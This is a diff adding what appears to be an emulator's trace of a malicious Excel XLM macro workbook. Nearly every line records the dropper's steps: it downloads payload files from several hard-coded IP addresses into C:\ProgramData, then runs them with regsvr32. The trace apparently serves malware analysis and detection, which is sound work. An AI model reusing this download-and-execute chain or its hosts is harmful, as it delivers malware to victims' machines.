@@ -1,0 +1,25 @@
+DOC:document                                     , Load              , opened Excel binary workbook (.xlsb); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Tiposa!G1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Tiposa!G1
+XLM:G22                                          , FullEvaluation    , 45000
+XLM:G25                                          , HostAction        , REGISTER(D17&D18,D19&"FileA",D20,"Drozd",,1,9)
+XLM:G38                                          , FullEvaluation    , GOTO(Tiposa1!G8)
+XLM:G9                                           , HostAction        , CALL("uRlMon","URLDownloadToFileA","JJCCBB",0,"http://185.106.123.106/45000.dat","C:\ProgramData\Yukoste1.ocx",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://185.106.123.106/45000.dat","C:\ProgramData\Yukoste1.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:G10                                          , HostAction        , CALL("uRlMon","URLDownloadToFileA","JJCCBB",0,"http://80.92.205.210/45000.dat","C:\ProgramData\Yukoste2.ocx",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://80.92.205.210/45000.dat","C:\ProgramData\Yukoste2.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:G11                                          , HostAction        , CALL("uRlMon","URLDownloadToFileA","JJCCBB",0,"http://66.70.218.35/45000.dat","C:\ProgramData\Yukoste3.ocx",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://66.70.218.35/45000.dat","C:\ProgramData\Yukoste3.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:G12                                          , HostAction        , CALL("uRlMon","URLDownloadToFileA","JJCCBB",0,"http://66.70.218.35/45000.dat2","C:\ProgramData\Yukoste4.ocx",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://66.70.218.35/45000.dat2","C:\ProgramData\Yukoste4.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:G13                                          , HostAction        , CALL("uRlMon","URLDownloadToFileA","JJCCBB",0,"http://185.106.123.106/45000.dat2","C:\ProgramData\Yukoste5.ocx",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://185.106.123.106/45000.dat2","C:\ProgramData\Yukoste5.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:G14                                          , HostAction        , CALL("uRlMon","URLDownloadToFileA","JJCCBB",0,"http://80.92.205.210/45000.dat2","C:\ProgramData\Yukoste6.ocx",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://80.92.205.210/45000.dat2","C:\ProgramData\Yukoste6.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:G16                                          , HostAction        , EXEC("regsvr32  C:\ProgramData\Yukoste1.ocx")
+XLM:G17                                          , HostAction        , EXEC("regsvr32 C:\ProgramData\Yukoste2.ocx")
+XLM:G18                                          , HostAction        , EXEC("regsvr32 C:\ProgramData\Yukoste3.ocx")
+XLM:G19                                          , HostAction        , EXEC("regsvr32 -e -n -i:&Tiposa!G22&  C:\ProgramData\Yukoste4.ocx")
+XLM:G20                                          , HostAction        , EXEC("regsvr32 -e -n -i:&Tiposa!G22&  C:\ProgramData\Yukoste5.ocx")
+XLM:G21                                          , HostAction        , EXEC("regsvr32 -e -n -i:&Tiposa!G22&  C:\ProgramData\Yukoste6.ocx")
+XLM:G24                                          , End               , HALT()
